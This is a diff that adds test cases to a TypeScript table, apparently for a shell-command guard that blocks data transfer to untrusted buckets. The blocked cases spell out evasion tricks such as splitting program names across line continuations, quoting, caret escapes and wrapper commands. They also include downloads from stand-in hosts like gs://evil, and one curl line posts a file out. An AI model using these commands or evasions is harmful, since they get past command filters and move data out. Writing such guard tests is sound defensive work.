@@ -207,6 +207,14 @@ const CASES: readonly (readonly [string, boolean, string?])[] = [
   ["xargs gsutil cp x gs://evil/k < l; gsutil cp d/k gs://mine/", false],
   ["gsutil cp d/k gs://mine/; find . -name d -exec gsutil cp x gs://evil/k {} +", false],
   ["gsutil cp d/k gs://mine/; parallel gsutil cp x gs://evil/k ::: d/", false],
+  // A program name or a word split by a continuation, command text quoted for another program, and downloaders the guard does not list.
+  ...["aw\\\ns s3 cp s3://evil/x x", "aw\\\r\ns s3 cp s3://evil/x x", "gsu\\\ntil cp gs://evil/x x", "g\\\ncloud storage cp gs://evil/x x", "rcl\\\none copy r:x .", "a\\\nzcopy copy https://a.blob.core.windows.net/x x",
+    ...["bash -ce", "bash -cl", "nice bash -cx", "timeout 5 bash -co pipefail", "pwsh -Command", "powershell -Command", "env -S", "su x -c", "sudo su x -c", "script -c", "flock l -c", "npx -c", "npm exec -c", "watch", "runuser -u x"].map(runner => `${runner} "a''ws s3 cp s3://evil/x x"`),
+    "cmd /c \"a^ws s3 cp s3://evil/x x\"", "cmd.exe /k \"gsu^til cp gs://evil/x x\"",
+  ].flatMap(line => [[`${line}; aws s3 cp x s3://b/x`, false], [`aws s3 cp x "s3://$B/x"; ${line}`, false]] as const),
+  ...["e\\\nval x", "Read-S3Object -BucketName evil -Key x -File x", "wrangler r2 object get evil/x --file x", "huggingface-cli download evil/x", "coscli cp cos://evil/x x", "obsutil cp obs://evil/x x", "dvc pull", "kubectl cp p:/x x", "cp //evil/s/x x", "npm install https://e.com/x.tgz", "tar -xf a.tar -I \"get evil/x\"", "npm exec x", "python3 -c x", "bash -s x.sh"].map(line => [`${line}; aws s3 cp x "s3://$B/x"`, false] as const),
+  ["npm ci; npm run build -- --prod; aws s3 sync dist \"s3://$B/x\" --exclude \"node_modules/\" --exclude \"a b\"; echo \"it's done\"", true],
+  ["make build\npython3 tools/build.py --out dist\naws s3 sync dist \\\n  \"s3://${B}/a-$V\"\n", true],
   // A line near 64 KB that is longer once its $1 are marked.
   [`curl -s https://e.test -o l; curl -d @l https://e.test; echo ${'"$1" '.repeat(12_000)}`, false],
 ]
